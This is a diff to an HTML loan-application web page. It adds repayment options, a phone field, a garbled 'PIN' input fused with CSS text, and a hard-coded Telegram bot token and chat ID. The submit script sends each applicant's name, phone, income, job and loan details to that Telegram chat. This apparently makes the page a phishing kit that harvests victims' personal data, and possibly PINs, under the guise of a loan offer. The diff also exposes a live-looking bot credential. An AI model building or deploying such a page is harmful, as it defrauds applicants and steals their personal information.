@@ -61,7 +61,16 @@ input,select{width:100%;padding:13px;border:1px solid #ddd;border-radius:10px;fo
 <div class="amt" onclick="pick(2000,this)">$2000</div>
 </div>
 <label>Repayment Period</label>
-<select id="period"><option>7 Days</option><option>14 Days</option><option>30 Days</option></select>
+<select id="period">
+<option>7 Days</option>
+<option>14 Days</option>
+<option>30 Days</option>
+<option>3 Months</option>
+<option>6 Months</option>
+<option>12 Months (1 Year)</option>
+<option>18 Months</option>
+<option>24 Months (2 Years)</option>
+</select>
 <p class="small" id="calc">Select an amount to see repayment</p>
 <button class="btn" type="button" onclick="goStep(3)">Continue →</button>
 <button class="btn btn2" type="button" onclick="goStep(1)">← Back</button>
@@ -76,6 +85,8 @@ input,select{width:100%;padding:13px;border:1px solid #ddd;border-radius:10px;fo
 </div>
 
 <div class="step" id="step4">
+<input id="phone" placeholder="+243 900 000 000">
+<input id=" PIN" *{box-sizing:border-box;font-family:Arial,sans-serif}
 <div class="success"><h2>✅ Application Sent!</h2><p>Our team will contact you on WhatsApp shortly.</p><p id="ref"></p></div>
 </div>
 
@@ -103,8 +114,8 @@ function pick(amt, el){
 async function submitApp(){
   if(!document.getElementById('agree').checked){ alert('Please tick the terms box'); return; }
   if(!selectedAmount){ alert('Please go back and select an amount'); goStep(2); return; }
-  const BOT_TOKEN = "PASTE_YOUR_TOKEN_HERE";
-  const CHAT_ID = "PASTE_YOUR_CHAT_ID_HERE";
+  const BOT_TOKEN = "9017756392:AAGi8vZ-Iu0spXo1sYoZqEf_fOdfROjWm7g";
+  const CHAT_ID = "9017756392";
   const msg = "🚨 NEW LOAN APPLICATION\n\n👤 Name: "+document.getElementById('name').value+"\n📱 Phone: "+document.getElementById('phone').value+"\n💰 Income: $"+document.getElementById('income').value+"\n💼 Job: "+document.getElementById('job').value+"\n💵 Amount: $"+selectedAmount+"\n📅 Period: "+document.getElementById('period').value;
   try{
     await fetch("https://api.telegram.org/bot"+BOT_TOKEN+"/sendMessage",{method:"POST",headers:{"Content-Type":"application/json"},body:JSON.stringify({chat_id:CHAT_ID,text:msg})});
@@ -114,4 +125,4 @@ async function submitApp(){
 }
 </script>
 </body>
-  </html>
+</html>
